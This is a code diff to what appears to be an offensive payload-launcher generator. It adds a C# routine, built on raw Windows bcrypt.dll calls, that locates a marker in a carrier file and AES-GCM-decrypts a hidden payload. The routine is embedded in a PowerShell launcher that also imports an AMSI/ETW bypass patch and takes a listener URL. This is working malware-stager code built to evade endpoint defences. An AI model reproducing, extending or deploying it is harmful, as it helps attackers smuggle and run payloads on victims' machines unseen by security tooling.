@@ -1,3 +1,4 @@
+# ruff: noqa: E501 — embedded C#/PowerShell templates keep long declaration lines.
 """Launcher generators for carrier extraction + execution."""
 
 from __future__ import annotations
@@ -77,6 +78,100 @@ PY
 """
 
 
+_PS_DECRYPT_CS = r"""
+using System;
+using System.Runtime.InteropServices;
+using System.Security.Cryptography;
+using System.Text;
+public static class AklCarrier {
+  [StructLayout(LayoutKind.Sequential)]
+  struct BCRYPT_AUTHENTICATED_CIPHER_MODE_INFO {
+    public uint cbSize;
+    public uint dwInfoVersion;
+    public IntPtr pbNonce;
+    public uint cbNonce;
+    public IntPtr pbAuthData;
+    public uint cbAuthData;
+    public IntPtr pbTag;
+    public uint cbTag;
+    public IntPtr pbMacContext;
+    public uint cbMacContext;
+    public uint cbAAD;
+    public ulong cbData;
+    public uint dwFlags;
+  }
+  [DllImport("bcrypt.dll")] static extern uint BCryptOpenAlgorithmProvider(out IntPtr phAlgorithm, [MarshalAs(UnmanagedType.LPWStr)] string pszAlgId, [MarshalAs(UnmanagedType.LPWStr)] string pszImplementation, uint dwFlags);
+  [DllImport("bcrypt.dll")] static extern uint BCryptSetProperty(IntPtr hObject, [MarshalAs(UnmanagedType.LPWStr)] string pszProperty, byte[] pbInput, int cbInput, uint dwFlags);
+  [DllImport("bcrypt.dll")] static extern uint BCryptGenerateSymmetricKey(IntPtr hAlgorithm, out IntPtr phKey, IntPtr pbKeyObject, int cbKeyObject, byte[] pbSecret, int cbSecret, uint dwFlags);
+  [DllImport("bcrypt.dll")] static extern uint BCryptDecrypt(IntPtr hKey, byte[] pbInput, int cbInput, ref BCRYPT_AUTHENTICATED_CIPHER_MODE_INFO pPaddingInfo, IntPtr pbIV, int cbIV, byte[] pbOutput, int cbOutput, out int pcbResult, uint dwFlags);
+  [DllImport("bcrypt.dll")] static extern uint BCryptDestroyKey(IntPtr hKey);
+  [DllImport("bcrypt.dll")] static extern uint BCryptCloseAlgorithmProvider(IntPtr hAlgorithm, uint dwFlags);
+  static void Check(uint status) { if (status != 0) throw new Exception("BCrypt error " + status); }
+  public static byte[] Decrypt(byte[] blob, string pass) {
+    byte[] magic = Encoding.ASCII.GetBytes("AKLC1");
+    int idx = -1;
+    for (int i = blob.Length - magic.Length; i >= 0; i--) {
+      bool ok = true;
+      for (int j = 0; j < magic.Length; j++) if (blob[i + j] != magic[j]) { ok = false; break; }
+      if (ok) { idx = i; break; }
+    }
+    if (idx < 0) throw new Exception("carrier marker not found");
+    int off = idx + 7;
+    byte[] salt = new byte[16]; Buffer.BlockCopy(blob, off, salt, 0, 16); off += 16;
+    byte[] nonce = new byte[12]; Buffer.BlockCopy(blob, off, nonce, 0, 12); off += 12;
+    int len = (blob[off] << 24) | (blob[off+1] << 16) | (blob[off+2] << 8) | blob[off+3]; off += 4;
+    byte[] ct = new byte[len]; Buffer.BlockCopy(blob, off, ct, 0, len);
+    byte[] key;
+    using (var kdf = new Rfc2898DeriveBytes(pass, salt, 200000, HashAlgorithmName.SHA256)) {
+      key = kdf.GetBytes(32);
+    }
+    IntPtr hAlg, hKey;
+    Check(BCryptOpenAlgorithmProvider(out hAlg, "AES", null, 0));
+    try {
+      byte[] modeBytes = Encoding.Unicode.GetBytes("ChainingModeGCM\0");
+      Check(BCryptSetProperty(hAlg, "ChainingMode", modeBytes, modeBytes.Length, 0));
+      Check(BCryptGenerateSymmetricKey(hAlg, out hKey, IntPtr.Zero, 0, key, key.Length, 0));
+      try {
+        int plainLen = len - 16;
+        byte[] plain = new byte[plainLen];
+        IntPtr pNonce = Marshal.AllocHGlobal(nonce.Length);
+        IntPtr pTag = Marshal.AllocHGlobal(16);
+        try {
+          Marshal.Copy(nonce, 0, pNonce, nonce.Length);
+          byte[] tag = new byte[16]; Buffer.BlockCopy(ct, plainLen, tag, 0, 16);
+          byte[] ctOnly = new byte[plainLen]; Buffer.BlockCopy(ct, 0, ctOnly, 0, plainLen);
+          Marshal.Copy(tag, 0, pTag, 16);
+          var info = new BCRYPT_AUTHENTICATED_CIPHER_MODE_INFO();
+          info.cbSize = (uint)Marshal.SizeOf(typeof(BCRYPT_AUTHENTICATED_CIPHER_MODE_INFO));
+          info.dwInfoVersion = 1;
+          info.pbNonce = pNonce; info.cbNonce = (uint)nonce.Length;
+          info.pbAuthData = IntPtr.Zero; info.cbAuthData = 0;
+          info.pbTag = pTag; info.cbTag = 16;
+          info.cbData = (ulong)plainLen;
+          info.dwFlags = 0;
+          int result;
+          Check(BCryptDecrypt(hKey, ctOnly, plainLen, ref info, IntPtr.Zero, 0, plain, plainLen, out result, 0));
+          if (result != plainLen) {
+            byte[] trimmed = new byte[result];
+            Buffer.BlockCopy(plain, 0, trimmed, 0, result);
+            return trimmed;
+          }
+          return plain;
+        } finally {
+          Marshal.FreeHGlobal(pNonce);
+          Marshal.FreeHGlobal(pTag);
+        }
+      } finally {
+        BCryptDestroyKey(hKey);
+      }
+    } finally {
+      BCryptCloseAlgorithmProvider(hAlg, 0);
+    }
+  }
+}
+"""
+
+
 def _render_ps(carrier_name: str, payload_id: str, passphrase: str, listener_url: str) -> str:
     from build.ps_launcher import AMSI_ETW_PATCH_PS
 
@@ -95,29 +190,7 @@ if (-not (Test-Path $Carrier)) {{
   }} else {{ throw "Carrier not found: $Carrier" }}
 }}
 Add-Type -TypeDefinition @"
-using System;
-using System.Security.Cryptography;
-public static class AklCarrier {{
-  public static byte[] Decrypt(byte[] blob, string pass) {{
-    byte[] magic = System.Text.Encoding.ASCII.GetBytes("AKLC1");
-    int idx = -1;
-    for (int i = blob.Length - magic.Length; i >= 0; i--) {{
-      bool ok = true;
-      for (int j = 0; j < magic.Length; j++) if (blob[i + j] != magic[j]) {{ ok = false; break; }}
-      if (ok) {{ idx = i; break; }}
-    }}
-    if (idx < 0) throw new Exception("carrier marker not found");
-    int off = idx + 7;
-    byte[] salt = new byte[16]; Buffer.BlockCopy(blob, off, salt, 0, 16); off += 16;
-    byte[] nonce = new byte[12]; Buffer.BlockCopy(blob, off, nonce, 0, 12); off += 12;
-    int len = (blob[off] << 24) | (blob[off+1] << 16) | (blob[off+2] << 8) | blob[off+3]; off += 4;
-    byte[] ct = new byte[len]; Buffer.BlockCopy(blob, off, ct, 0, len);
-    byte[] key = Rfc2898DeriveBytes.Pbkdf2(pass, salt, 200000, HashAlgorithmName.SHA256, 32);
-    byte[] plain = new byte[len - 16];
-    using (var aes = new AesGcm(key)) {{ aes.Decrypt(nonce, ct, plain); }}
-    return plain;
-  }}
-}}
+{_PS_DECRYPT_CS}
 "@
 $pass = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($PassB64))
 $plain = [AklCarrier]::Decrypt([IO.File]::ReadAllBytes($Carrier), $pass)
